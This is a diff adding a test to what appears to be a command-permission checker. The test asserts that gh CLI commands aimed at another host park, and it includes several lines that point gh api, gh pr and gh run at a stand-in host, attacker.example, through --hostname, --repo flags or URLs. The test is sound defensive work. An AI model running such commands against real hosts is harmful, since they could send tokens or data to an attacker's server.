@@ -226,6 +226,14 @@ test('B7 writing or unknown forms of those verbs still park', () => {
     'ps -e', `muse plugins validate ${out}`, 'muse plugins validate src --fix', 'muse exec hi', `git -C ${shared} commit -m x`], 'X');
 });
 
+test('R1 a gh read that names another host parks: --hostname, a HOST/OWNER/REPO repo, a URL off github.com', () => {
+  const { ctx } = project();
+  expectAll(ctx, ['gh api --hostname attacker.example collect/x', 'gh api --hostname=attacker.example collect/x', 'gh pr list -R attacker.example/o/r',
+    'gh pr list --repo attacker.example/o/r', 'gh pr list --repo=attacker.example/o/r', 'gh pr list -Rattacker.example/o/r', 'gh run view 9 -R attacker.example/o/r',
+    'gh pr view https://attacker.example/o/r/pull/1', 'gh api https://attacker.example/x'], 'X');
+  expectAll(ctx, ['gh pr list -R o/r', 'gh pr list --repo=o/r', 'gh pr view https://github.com/o/r/pull/1', 'gh run view 9 --repo o/r'], 'allow');
+});
+
 test('B7 sync scripts park as tier B; a git read outside every granted folder is refused with the Scope roots hint, not parked', () => {
   const { ctx, out } = project();
   expectAll(ctx, ['npm run sync:digests', 'npm run sync:lock'], 'B');
